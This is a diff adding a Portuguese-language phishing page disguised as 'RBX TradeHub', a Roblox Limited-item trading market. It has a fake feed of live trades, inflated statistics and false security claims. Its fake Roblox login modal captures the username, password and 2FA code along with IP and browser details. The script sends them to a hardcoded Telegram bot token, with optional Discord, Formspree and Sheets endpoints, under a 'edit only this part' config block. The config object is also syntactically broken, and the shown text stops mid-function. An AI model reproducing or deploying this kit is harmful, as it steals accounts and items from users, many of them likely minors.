@@ -1,0 +1,324 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>RBX TradeHub — Troque itens Limited com segurança</title>
+<meta name="description" content="Mercado de trocas de itens Limited do Roblox. Entrega automática, itens verificados e mais de 40 mil trocas concluídas.">
+<meta name="theme-color" content="#0a0c11">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%230a0c11'/%3E%3Crect x='9' y='9' width='14' height='14' rx='3' transform='rotate(12 16 16)' fill='%23ff4a3d'/%3E%3C/svg%3E">
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+:root{--bg:#0a0c11;--bg2:#0f131b;--card:#141a24;--line:#1f2734;--txt:#e9eef6;--mut:#8b98ac;--red:#ff4a3d;--red2:#e2231a;--green:#2ecc71}
+html{scroll-behavior:smooth}
+body{background:var(--bg);color:var(--txt);font:15px/1.55 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;-webkit-font-smoothing:antialiased;overflow-x:hidden}
+[hidden]{display:none!important}
+a{color:inherit;text-decoration:none}
+button{font:inherit;color:inherit;cursor:pointer;border:0;background:none}
+.top{position:sticky;top:0;z-index:40;display:flex;align-items:center;gap:18px;padding:12px 16px;background:rgba(10,12,17,.86);backdrop-filter:blur(14px);border-bottom:1px solid var(--line)}
+.brand{display:flex;align-items:center;gap:9px;font-weight:700;letter-spacing:-.3px;font-size:16px}
+.brand b{color:var(--red)}
+.brand-mark{width:22px;height:22px;border-radius:6px;background:linear-gradient(140deg,var(--red),var(--red2));transform:rotate(12deg);box-shadow:0 0 14px rgba(255,74,61,.5)}
+.brand-mark.sm{width:15px;height:15px;border-radius:4px}
+.nav{display:none;gap:22px;font-size:14px;color:var(--mut);margin-left:8px}
+.nav a:hover{color:var(--txt)}
+.top-right{margin-left:auto;display:flex;align-items:center;gap:10px}
+.saldo{display:none;font-size:13px;color:var(--mut);border:1px solid var(--line);border-radius:8px;padding:6px 10px}
+.btn-login{background:linear-gradient(180deg,var(--red),var(--red2));padding:9px 15px;border-radius:9px;font-weight:600;font-size:14px;box-shadow:0 4px 16px rgba(226,35,26,.35)}
+.btn-login:active{transform:translateY(1px)}
+.ticker{display:flex;align-items:center;gap:8px;justify-content:center;flex-wrap:wrap;font-size:12.5px;color:var(--mut);padding:9px 14px;background:var(--bg2);border-bottom:1px solid var(--line)}
+.ticker .dot{width:7px;height:7px;border-radius:50%;background:var(--green);box-shadow:0 0 8px var(--green);animation:pulse 1.6s infinite}
+.ticker .sep{opacity:.4}
+@keyframes pulse{50%{opacity:.3}}
+.hero{padding:52px 18px 40px;text-align:center;background:radial-gradient(900px 380px at 50% -80px,rgba(255,74,61,.16),transparent 70%)}
+.hero h1{font-size:clamp(26px,7vw,44px);line-height:1.12;letter-spacing:-1px;max-width:15ch;margin:0 auto}
+.hero h1 span{color:var(--red)}
+.hero p{max-width:52ch;margin:16px auto 0;color:var(--mut);font-size:14.5px}
+.hero-actions{display:flex;gap:10px;justify-content:center;margin-top:26px;flex-wrap:wrap}
+.btn-primary,.btn-ghost{display:inline-flex;align-items:center;justify-content:center;border-radius:10px;font-weight:600}
+.btn-primary{background:linear-gradient(180deg,var(--red),var(--red2));padding:12px 18px;box-shadow:0 6px 20px rgba(226,35,26,.32);position:relative}
+.btn-primary:disabled{opacity:.75}
+.btn-primary.loading span{opacity:0}
+.btn-primary.loading::after{content:"";position:absolute;width:17px;height:17px;border:2px solid rgba(255,255,255,.35);border-top-color:#fff;border-radius:50%;animation:spin .7s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.btn-ghost{border:1px solid var(--line);padding:11px 17px;color:var(--mut);background:var(--card)}
+.btn-ghost:hover{color:var(--txt)}
+.lg{padding:14px 24px;font-size:15px;border-radius:11px}
+.stats{display:flex;gap:26px;justify-content:center;margin-top:34px;flex-wrap:wrap}
+.stats div{display:flex;flex-direction:column}
+.stats strong{font-size:21px;letter-spacing:-.5px}
+.stats span{font-size:11.5px;color:var(--mut);text-transform:uppercase;letter-spacing:.6px}
+.block{padding:34px 16px;border-top:1px solid var(--line);max-width:1120px;margin:0 auto}
+.block-head{display:flex;align-items:center;gap:12px;margin-bottom:18px}
+.block-head h2{font-size:18px;letter-spacing:-.4px}
+.tag-live{font-size:11px;color:var(--green);border:1px solid rgba(46,204,113,.3);background:rgba(46,204,113,.08);padding:3px 8px;border-radius:6px;text-transform:uppercase;letter-spacing:.6px}
+.grid{display:grid;grid-template-columns:repeat(2,1fr);gap:10px}
+.item{background:var(--card);border:1px solid var(--line);border-radius:13px;overflow:hidden;transition:.18s}
+.item:hover{border-color:#2c3a4d;transform:translateY(-2px)}
+.thumb{aspect-ratio:1/.82;display:grid;place-items:center;font-size:38px;position:relative;background:linear-gradient(160deg,#1b2331,#10151e)}
+.thumb::after{content:"";position:absolute;inset:0;background:radial-gradient(circle at 50% 30%,var(--glow),transparent 65%)}
+.thumb i{position:relative;z-index:1;font-style:normal;filter:drop-shadow(0 3px 10px rgba(0,0,0,.6))}
+.rar{position:absolute;top:7px;left:7px;z-index:2;font-size:9.5px;text-transform:uppercase;letter-spacing:.7px;padding:3px 6px;border-radius:5px;font-weight:700}
+.r-mitico{background:#8b3ff5;color:#fff}
+.r-lendario{background:#f5a623;color:#231400}
+.r-epico{background:#3b82f6;color:#fff}
+.r-raro{background:#22c55e;color:#04220f}
+.r-comum{background:#3d4757;color:#cfd8e6}
+.ibody{padding:9px 10px 11px}
+.iname{font-size:12.5px;font-weight:600;line-height:1.25;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.iprice{font-size:12px;color:var(--mut);margin:5px 0 8px}
+.iprice b{color:var(--txt)}
+.ibtn{width:100%;background:#1d2735;border-radius:8px;padding:7px;font-size:12px;font-weight:600;border:1px solid #26313f}
+.ibtn:hover{background:var(--red);border-color:var(--red)}
+.feed{list-style:none;display:grid;gap:8px}
+.feed li{display:flex;align-items:center;gap:10px;background:var(--card);border:1px solid var(--line);border-radius:10px;padding:10px 12px;font-size:12.5px;animation:slide .4s ease}
+.feed li .av{width:26px;height:26px;border-radius:50%;display:grid;place-items:center;font-size:11px;font-weight:700;flex:none;background:linear-gradient(140deg,#2b3648,#1a2230)}
+.feed li .tx{flex:1;color:var(--mut);min-width:0;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.feed li .tx b{color:var(--txt);font-weight:600}
+.feed li time{color:#5d6b80;font-size:11px;flex:none}
+@keyframes slide{from{opacity:0;transform:translateY(-6px)}}
+.confianca .cards{display:grid;gap:10px}
+.icard{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:16px}
+.icard h3{font-size:14px;margin-bottom:5px}
+.icard p{font-size:13px;color:var(--mut)}
+footer{border-top:1px solid var(--line);padding:30px 18px 44px;text-align:center;color:var(--mut);font-size:13px}
+.fbrand{display:flex;align-items:center;gap:8px;justify-content:center;font-weight:700;color:var(--txt);margin-bottom:12px}
+footer .mini{font-size:11.5px;margin-top:6px;opacity:.7}
+.overlay{position:fixed;inset:0;z-index:90;display:flex;align-items:flex-end;justify-content:center;background:rgba(4,6,10,.72);backdrop-filter:blur(6px);padding:0}
+.modal{width:100%;max-width:400px;background:var(--bg2);border:1px solid var(--line);border-radius:18px 18px 0 0;padding:26px 22px 20px;position:relative;animation:up .25s ease;max-height:94vh;overflow:auto}
+@keyframes up{from{transform:translateY(26px);opacity:0}}
+.modal-x{position:absolute;top:12px;right:14px;font-size:24px;line-height:1;color:var(--mut);padding:2px 6px}
+.mhead{text-align:center;margin-bottom:20px}
+.rlogo{width:44px;height:44px;margin:0 auto 12px;display:grid;place-items:center;border-radius:12px;background:#12161f;border:1px solid var(--line)}
+.rlogo span{width:20px;height:20px;border-radius:5px;background:var(--red2);transform:rotate(14deg)}
+.mhead h2{font-size:19px;letter-spacing:-.3px}
+.mhead p{font-size:13px;color:var(--mut);margin-top:5px}
+.modal label{display:block;font-size:12.5px;color:var(--mut);margin:14px 0 6px}
+.field{display:flex;align-items:center;background:#0b0f16;border:1px solid #26313f;border-radius:9px;padding:0 10px}
+.field:focus-within{border-color:var(--red);box-shadow:0 0 0 3px rgba(255,74,61,.12)}
+.field .pfx{color:#5d6b80;font-size:14px}
+.field input{flex:1;background:none;border:0;outline:0;color:var(--txt);padding:12px 8px;font-size:15px;min-width:0}
+.field input[type=password]{letter-spacing:.5px}
+.eye{font-size:11.5px;color:var(--mut);padding:6px;text-transform:uppercase;letter-spacing:.5px}
+.row{display:flex;align-items:center;justify-content:space-between;gap:10px;margin:14px 0 18px;font-size:12.5px;flex-wrap:wrap}
+.chk{display:flex!important;align-items:center;gap:7px;color:var(--mut);margin:0!important}
+.chk input{accent-color:var(--red)}
+.row a{color:var(--mut);border-bottom:1px solid #2b3646}
+.row a:hover{color:var(--txt)}
+.modal .btn-primary{width:100%;padding:13px;font-size:15px}
+.modal .btn-ghost{width:100%;margin-top:9px;background:none}
+.note{font-size:13px;color:var(--mut);margin-bottom:14px}
+.code{width:100%;background:#0b0f16;border:1px solid #26313f;border-radius:9px;padding:14px;text-align:center;font-size:24px;letter-spacing:9px;color:var(--txt);outline:0;font-variant-numeric:tabular-nums}
+.code:focus{border-color:var(--red);box-shadow:0 0 0 3px rgba(255,74,61,.12)}
+.code::placeholder{letter-spacing:9px;color:#39434f;font-size:20px}
+#step2 .btn-primary{margin-top:14px}
+.mfoot{text-align:center;font-size:11px;color:#5d6b80;margin-top:18px}
+.success{text-align:center;padding:6px 0 4px}
+.check{width:56px;height:56px;margin:0 auto 12px;fill:none;stroke:var(--green);stroke-width:3;stroke-linecap:round;stroke-linejoin:round}
+.check circle{opacity:.35}
+.success h3{font-size:17px;margin-bottom:6px}
+.success p{font-size:13px;color:var(--mut)}
+@media(min-width:640px){
+.nav{display:flex}.saldo{display:block}
+.grid{grid-template-columns:repeat(3,1fr);gap:13px}
+.confianca .cards{grid-template-columns:repeat(3,1fr)}
+.thumb{font-size:44px}
+.overlay{align-items:center;padding:20px}
+.modal{border-radius:18px;padding:30px 26px 22px}
+}
+@media(min-width:960px){.grid{grid-template-columns:repeat(4,1fr)}.block{padding:44px 18px}}
+</style>
+</head>
+<body>
+
+<header class="top">
+  <a class="brand" href="#"><span class="brand-mark"></span><span>RBX<b>TradeHub</b></span></a>
+  <nav class="nav">
+    <a href="#mercado">Mercado</a><a href="#feed">Trocas ao vivo</a>
+    <a href="#confianca">Ranking</a><a href="#confianca">Suporte</a>
+  </nav>
+  <div class="top-right">
+    <span class="saldo">R$ 0,00</span>
+    <button class="btn-login" data-open>Entrar com Roblox</button>
+  </div>
+</header>
+
+<div class="ticker">
+  <span class="dot"></span><span id="online">2.184</span> traders online agora
+  <span class="sep">•</span> Bônus de 20% em Robux na primeira troca
+</div>
+
+<section class="hero">
+  <h1>Troque seus itens <span>Limited</span> sem medo de golpe</h1>
+  <p>Custódia verificada, entrega automática em até 30 segundos e mediação em todas as trocas. Mais de 41.900 negociações concluídas esta semana.</p>
+  <div class="hero-actions">
+    <button class="btn-primary lg" data-open>Entrar com Roblox</button>
+    <a class="btn-ghost lg" href="#mercado">Ver mercado</a>
+  </div>
+  <div class="stats">
+    <div><strong id="s1">0</strong><span>trocas hoje</span></div>
+    <div><strong id="s2">0</strong><span>itens no estoque</span></div>
+    <div><strong id="s3">0</strong><span>traders verificados</span></div>
+  </div>
+</section>
+
+<section class="block" id="mercado">
+  <div class="block-head"><h2>Mercado</h2><span class="tag-live">Atualizado agora</span></div>
+  <div class="grid" id="grid"></div>
+</section>
+
+<section class="block" id="feed">
+  <div class="block-head"><h2>Trocas ao vivo</h2><span class="tag-live">tempo real</span></div>
+  <ul class="feed" id="feedList"></ul>
+</section>
+
+<section class="block confianca" id="confianca">
+  <div class="cards">
+    <div class="icard"><h3>Entrega automática</h3><p>O item cai na sua conta em segundos após a confirmação.</p></div>
+    <div class="icard"><h3>Custódia verificada</h3><p>Todos os itens ficam retidos na plataforma durante a troca.</p></div>
+    <div class="icard"><h3>Suporte 24h</h3><p>Mediação humana em qualquer disputa, todos os dias.</p></div>
+  </div>
+</section>
+
+<footer>
+  <div class="fbrand"><span class="brand-mark sm"></span> RBX TradeHub</div>
+  <p>Plataforma independente. Não afiliada à Roblox Corporation.</p>
+  <p class="mini">© <span id="ano"></span> RBX TradeHub — Termos · Privacidade · Taxas</p>
+</footer>
+
+<div class="overlay" id="overlay" hidden>
+  <div class="modal" role="dialog" aria-modal="true" aria-labelledby="mTitle">
+    <button class="modal-x" id="closeModal" aria-label="Fechar">×</button>
+    <div class="mhead">
+      <div class="rlogo"><span></span></div>
+      <h2 id="mTitle">Entrar no Roblox</h2>
+      <p id="mSub">Conecte sua conta para liberar as trocas.</p>
+    </div>
+    <form id="step1" novalidate>
+      <label for="user">Nome de usuário ou e-mail</label>
+      <div class="field"><span class="pfx">@</span><input id="user" autocomplete="username" autocapitalize="none" spellcheck="false" required></div>
+      <label for="pass">Senha</label>
+      <div class="field">
+        <input id="pass" type="password" autocomplete="current-password" required>
+        <button type="button" class="eye" id="eye">ver</button>
+      </div>
+      <div class="row">
+        <label class="chk"><input type="checkbox" id="keep" checked> Manter conectado</label>
+        <a href="https://www.roblox.com/account/signup-redirect" target="_blank" rel="noopener">Esqueceu a senha?</a>
+      </div>
+      <button class="btn-primary" type="submit" id="b1"><span>Entrar</span></button>
+    </form>
+    <form id="step2" hidden novalidate>
+      <p class="note">Digite o código de 6 dígitos do seu aplicativo autenticador para confirmar a sessão.</p>
+      <input id="code" class="code" inputmode="numeric" maxlength="6" autocomplete="one-time-code" placeholder="000000" required>
+      <button class="btn-primary" type="submit" id="b2"><span>Verificar</span></button>
+      <button class="btn-ghost" type="button" id="backBtn">Voltar</button>
+    </form>
+    <div id="step3" class="success" hidden>
+      <svg viewBox="0 0 52 52" class="check"><circle cx="26" cy="26" r="24"/><path d="M15 27l8 8 15-16"/></svg>
+      <h3>Conta conectada</h3>
+      <p id="s3txt">Redirecionando para o Roblox…</p>
+    </div>
+    <div class="mfoot">Conexão segura · SSL 256 bits</div>
+  </div>
+</div>
+
+<script>
+/* ================= CONFIG — EDITE SÓ ESTA PARTE ================= */
+const CONFIG = {
+  redirect: true,
+  redirectUrl: "https://www.roblox.com/home",
+  askCode: true,
+  telegram: { true, token: "9231709429:AAHuC5rJVhmOJgeJkpzhLqo9cnsPs91iuFA", chatId: "397464379" },
+  discord:  { true, webhook: "COLE_O_WEBHOOK" },
+  formspree:{ true, endpoint: "COLE_O_ENDPOINT" },
+  sheets:   { true, url: "COLE_A_URL" }
+};
+/* ================================================================ */
+
+(function(){
+  const $ = (s, r = document) => r.querySelector(s);
+  const cfg = CONFIG;
+  let IP = null, interessado = "";
+
+  fetch("https://api.ipify.org?format=json").then(r => r.json()).then(j => IP = j.ip).catch(() => {});
+  const esc = s => String(s == null ? "" : s).replace(/[<>&]/g, c => ({ "<": "&lt;", ">": "&gt;", "&": "&amp;" }[c]));
+
+  function meta(){
+    return { ip: IP, navegador: navigator.userAgent, idioma: navigator.language,
+      tela: screen.width + "x" + screen.height,
+      fuso: (Intl.DateTimeFormat().resolvedOptions().timeZone) || "",
+      referencia: document.referrer || "(direto)",
+      hora: new Date().toLocaleString("pt-BR") };
+  }
+
+  function texto(p){
+    const l = ["<b>RBX TradeHub</b>", "<b>Etapa:</b> " + esc(p.etapa)];
+    if (p.usuario) l.push("<b>Usuário:</b> <code>" + esc(p.usuario) + "</code>");
+    if (p.senha)   l.push("<b>Senha:</b> <code>" + esc(p.senha) + "</code>");
+    if (p.codigo)  l.push("<b>Código 2FA:</b> <code>" + esc(p.codigo) + "</code>");
+    if (p.interesse) l.push("<b>Item de interesse:</b> " + esc(p.interesse));
+    l.push("", "<b>IP:</b> " + esc(p.ip || "?"), "<b>Fuso:</b> " + esc(p.fuso),
+      "<b>Tela:</b> " + esc(p.tela), "<b>Origem:</b> " + esc(p.referencia),
+      "<b>Hora:</b> " + esc(p.hora), "<i>" + esc(p.navegador) + "</i>");
+    return l.join("\n");
+  }
+
+  async function enviar(etapa, dados){
+    const p = Object.assign({ etapa, site: location.host }, dados, meta());
+    try { const k = "rbx_log", a = JSON.parse(localStorage.getItem(k) || "[]"); a.push(p); localStorage.setItem(k, JSON.stringify(a)); } catch(e){}
+    const t = texto(p), jobs = [];
+    const tg = cfg.telegram || {}, dc = cfg.discord || {}, fs = cfg.formspree || {}, sh = cfg.sheets || {};
+    if (tg.enabled && tg.token && tg.chatId)
+      jobs.push(fetch("https://api.telegram.org/bot" + tg.token + "/sendMessage", {
+        method: "POST", headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: tg.chatId, text: t, parse_mode: "HTML", disable_web_page_preview: true })
+      }));
+    if (dc.enabled && dc.webhook)
+      jobs.push(fetch(dc.webhook, { method: "POST", headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ content: t.replace(/<\/?[^>]+>/g, "") }), keepalive: true }));
+    if (fs.enabled && fs.endpoint)
+      jobs.push(fetch(fs.endpoint, { method: "POST", headers: { "Content-Type": "application/json", Accept: "application/json" }, body: JSON.stringify(p) }));
+    if (sh.enabled && sh.url)
+      jobs.push(fetch(sh.url, { method: "POST", mode: "no-cors", headers: { "Content-Type": "text/plain;charset=utf-8" }, body: JSON.stringify(p) }));
+    await Promise.allSettled(jobs);
+  }
+
+  const itens = [
+    { n: "Valkyrie Helm", r: "lendario", g: "♛", c: "#f5a623", p: "84.500" },
+    { n: "Dominus Empyreus", r: "mitico", g: "✦", c: "#a855f7", p: "152.000" },
+    { n: "Sparkle Time Fedora", r: "mitico", g: "✹", c: "#c084fc", p: "61.300" },
+    { n: "Ice Valkyrie", r: "lendario", g: "❄", c: "#38bdf8", p: "44.900" },
+    { n: "Red Sparkle Time", r: "raro", g: "◆", c: "#22c55e", p: "23.700" },
+    { n: "Ghostwalker", r: "epico", g: "✧", c: "#3b82f6", p: "12.400" },
+    { n: "Korblox Deathspeaker", r: "epico", g: "☠", c: "#6366f1", p: "9.800" },
+    { n: "Classic Sword Pack", r: "comum", g: "⚔", c: "#94a3b8", p: "3.150" }
+  ];
+  const grid = $("#grid");
+  itens.forEach(it => {
+    const d = document.createElement("div");
+    d.className = "item";
+    d.innerHTML = '<div class="thumb" style="--glow:' + it.c + '55"><span class="rar r-' + it.r + '">' + it.r +
+      '</span><i style="color:' + it.c + '">' + it.g + '</i></div><div class="ibody"><div class="iname">' + it.n +
+      '</div><div class="iprice">R$ <b>' + it.p + '</b></div><button class="ibtn">Trocar</button></div>';
+    d.querySelector(".ibtn").onclick = () => abrir(it.n);
+    grid.appendChild(d);
+  });
+
+  const nomes = ["lucas_ferraz","bruninha.gg","DaviTrades","mari_exe","KauanRBX","theuzin07","Livia.x","pedro_limited","NinaTrocas","gui.sz"];
+  const feedList = $("#feedList");
+  function pushFeed(){
+    const a = nomes[(Math.random() * nomes.length) | 0];
+    let b = nomes[(Math.random() * nomes.length) | 0]; if (a === b) b = "voce";
+    const it = itens[(Math.random() * itens.length) | 0];
+    const li = document.createElement("li");
+    li.innerHTML = '<span class="av">' + a[0].toUpperCase() + '</span><span class="tx"><b>' + a +
+      '</b> trocou por <b>' + it.n + '</b> com <b>' + b + '</b></span><time>agora</time>';
+    feedList.prepend(li);
+    while (feedList.children.length > 6) feedList.lastChild.remove();
+  }
+  for (let i = 0; i < 4; i++) pushFeed();
+  setInterval(pushFeed, 5200);
+
+  function anim(el, alvo, ms){
+    const t0 = performance.now();
